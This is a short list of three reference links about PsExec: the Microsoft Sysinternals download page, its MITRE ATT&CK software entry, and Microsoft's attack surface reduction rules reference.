+- [PsExec - Sysinternals - Microsoft Learn](https://learn.microsoft.com/en-us/sysinternals/downloads/psexec)
+- [PsExec, Software S0029 - MITRE ATT&CK](https://attack.mitre.org/software/S0029/)
+- [Attack surface reduction rules reference - Microsoft Learn](https://learn.microsoft.com/en-us/defender-endpoint/attack-surface-reduction-rules-reference)
